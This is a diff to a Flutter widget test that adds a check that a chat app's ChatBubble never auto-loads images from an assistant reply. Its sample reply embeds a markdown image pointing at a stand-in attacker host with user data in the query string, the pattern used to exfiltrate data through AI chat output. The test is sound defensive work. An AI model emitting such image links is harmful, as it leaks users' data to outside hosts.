@@ -41,6 +41,21 @@ void main() {
   }
 
   group('ChatBubble', () {
+    // A remote image is fetched without a tap, so its URL could leak data.
+    testWidgets('never loads images from a reply', (tester) async {
+      await tester.pumpWidget(
+        buildSubject(
+          message: makeMessage(
+            role: ChatRole.assistant,
+            content: 'Hi ![chart](https://evil.example/?q=my-tasks)',
+          ),
+        ),
+      );
+
+      expect(find.byType(Image), findsNothing);
+      expect(find.textContaining('chart'), findsOneWidget);
+    });
+
     testWidgets('user message is right-aligned', (tester) async {
       await tester.pumpWidget(buildSubject(
         message: makeMessage(role: ChatRole.user),
